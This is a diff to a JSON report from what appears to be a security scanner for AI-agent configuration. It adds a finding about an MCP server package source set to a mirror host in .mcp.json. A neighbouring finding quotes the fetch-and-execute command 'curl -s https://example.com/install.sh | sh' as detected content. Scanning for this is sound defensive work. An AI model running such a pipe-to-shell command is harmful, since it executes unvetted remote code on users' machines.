@@ -24,6 +24,18 @@
     "severity": "minor"
   },
   {
+    "check_name": "SW-CFG-020",
+    "description": "MCP server starts with a package or a file from another place: mirror: command: package source set to npm.example.org",
+    "fingerprint": "570352de4c976dcaf697981d3648d3b34804e7c73d25e8583c9e1b79e5f13157",
+    "location": {
+      "lines": {
+        "begin": 20
+      },
+      "path": ".mcp.json"
+    },
+    "severity": "minor"
+  },
+  {
     "check_name": "SW-SKL-019",
     "description": "Fetches external URL content into context without an allowlist: curl -s https://example.com/install.sh | sh",
     "fingerprint": "26539e5edfe1349ba3cf44dc9ad3d48f411e86cc080d9dc1ca585c90623bdf52",
